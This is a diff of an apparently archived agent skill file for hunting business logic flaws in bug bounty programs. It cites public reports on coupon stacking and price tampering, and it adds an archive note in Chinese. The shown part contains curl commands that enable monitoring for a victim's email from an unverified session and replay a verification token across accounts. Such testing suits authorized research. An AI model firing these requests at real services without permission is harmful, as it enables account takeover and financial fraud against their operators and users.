@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/hunt-business-logic/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/hunt-business-logic/SKILL.md on 2026-10-21 -->
+
 ---
 name: hunt-business-logic
 description: Hunting skill for business logic vulnerabilities. Built from 12 public bug bounty reports. Covers coupon-race-stacking (Instacart, Stripe, Reverb), negative-quantity-in-cart price tampering (Upserve, Eternal/Zomato), decimal/fraction price-field overflow (Shipt), client-side checkout amount trust on PayPal redirect (WordPress.org), price-per-unit mass-assignment (Krisp), and archived-price swap / cart-TOCTOU (Stripe). Use when hunting business logic — heavy emphasis on financial-impact-demonstrated cases.
@@ -9,6 +11,9 @@ license: MIT
 category: redteam
 tags: [business-logic, hunt, redteam]
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/hunt-business-logic`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-business-logic/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/hunt-business-logic`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-business-logic/…')`，不要相对 `references/legacy/` 解析。
 
@@ -117,11 +122,11 @@ curl --max-time 30 --connect-timeout 10 -s https://target.com/assets/app.js | gr
 curl --max-time 30 --connect-timeout 10 -s -X POST https://monitor.target.com/api/monitoring/enable \
   -H "Cookie: session=<your_unverified_session>" \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>"}'
+  -d '{"email":"victim@example.com"}'
 
 # Replay verification token on different account
 curl --max-time 30 --connect-timeout 10 -X POST https://target.com/verify \
-  -d 'token=VALID_TOKEN_FROM_ACCOUNT_A&email=<EMAIL-REDACTED>'
+  -d 'token=VALID_TOKEN_FROM_ACCOUNT_A&email=account_b@example.com'
 ```
 
 **Grep patterns for client-side logic issues:**
